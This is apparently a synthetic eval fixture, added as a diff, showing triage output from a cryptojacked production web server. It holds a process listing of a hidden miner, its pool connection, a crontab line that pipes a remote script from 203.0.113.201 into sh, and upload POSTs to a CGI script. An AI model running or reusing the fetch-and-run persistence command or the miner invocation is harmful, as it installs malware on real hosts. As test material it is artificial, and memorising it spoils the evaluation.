@@ -1,0 +1,21 @@
+# SYNTHETIC fixture for OpenSRE evals. Output collected via SSM Run Command on i-0123456789abcdef0 (Amazon Linux 2023, prod web tier, account 111122223333) on 2026-12-05T06:40Z. GuardDuty raised a CryptoCurrency finding for this instance at 06:12Z. Not real data.
+$ ps -eo pid,ppid,user,lstart,%cpu,%mem,cmd --sort=-%cpu | head -6
+  PID  PPID USER     STARTED                   %CPU %MEM CMD
+ 4411     1 apache   Fri Dec  5 03:02:11 2026  388  2.1 /dev/shm/.x/kworkerds -o stratum+tcp://pool.example.invalid:3333 -u 4SYNTHETICWALLETADDRESS --donate-level 1 -t 4
+ 1022     1 apache   Thu Dec  4 10:00:01 2026  3.2  4.5 /usr/sbin/httpd -DFOREGROUND
+  880     1 root     Thu Dec  4 09:59:50 2026  0.4  0.8 /usr/bin/amazon-ssm-agent
+    1     0 root     Thu Dec  4 09:59:40 2026  0.0  0.1 /usr/lib/systemd/systemd
+
+$ ls -la /proc/4411/exe
+lrwxrwxrwx 1 apache apache 0 Dec  5 06:40 /proc/4411/exe -> /dev/shm/.x/kworkerds (deleted)
+
+$ ss -tanp | grep ESTAB
+ESTAB 0 0 10.0.3.15:49822 203.0.113.200:3333 users:(("kworkerds",pid=4411,fd=7))
+ESTAB 0 0 10.0.3.15:443   198.51.100.60:55110 users:(("httpd",pid=1022,fd=12))
+
+$ crontab -l -u apache
+*/10 * * * * curl -fsSL http://203.0.113.201/k.sh | sh >/dev/null 2>&1
+
+$ grep -i "POST /cgi-bin" /var/log/httpd/access_log | tail -2
+203.0.113.201 - - [05/Dec/2026:03:01:58 +0000] "POST /cgi-bin/upload.cgi HTTP/1.1" 200 312 "-" "curl/7.88"
+203.0.113.201 - - [05/Dec/2026:03:02:05 +0000] "POST /cgi-bin/upload.cgi HTTP/1.1" 200 128 "-" "curl/7.88"
